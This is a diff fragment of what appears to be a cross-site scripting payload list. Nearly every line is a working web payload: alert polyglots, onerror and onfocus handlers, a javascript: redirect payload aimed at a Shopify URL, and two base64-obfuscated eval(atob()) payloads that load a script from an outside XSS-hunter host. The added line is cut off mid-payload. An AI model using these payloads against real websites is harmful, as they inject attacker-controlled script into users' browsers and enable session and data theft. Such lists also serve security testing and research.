@@ -78,11 +78,4 @@ javascript:prompt(document.domain)&return_to=https%3A%2F%2Fapp.shopify.com%2Fser
 <details open="" ontoggle="confirm()">
 #'&gt;</details></svg>
 templates.input = _.template('<input class="<%= className %>" type="<%= type %>" name="<%= name %>" <%= extras %> />');
-';alert(String.fromCharCode(88,83,83))//';alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//";alert(String.fromCharCode(88,83,83))//--></SCRIPT>">'><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT>
-ABC<script>alert(1)</script><img src=1 onerror=alert(2)>
-<style></style><img src onerror=alert(1)>
-<style>/*</style><img src onerror=alert(1)>*/
-"><input onfocus=eval(atob(this.id)) id=dmFyIGE9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgic2NyaXB0Iik7YS5zcmM9Imh0dHBzOi8vc3liM3JkY29tLnhzcy5odCI7ZG9jdW1lbnQuYm9keS5hcHBlbmRDaGlsZChhKTs&#61; autofocus>
-"><video><source onerror=eval(atob(this.id)) id=dmFyIGE9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgic2NyaXB0Iik7YS5zcmM9Imh0dHBzOi8vc3liM3JkY29tLnhzcy5odCI7ZG9jdW1lbnQuYm9keS5hcHBlbmRDaGlsZChhKTs&#61;>
-jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
-<a 
+';alert(String.fromCharCode(88,83,83))//';alert(String.fr
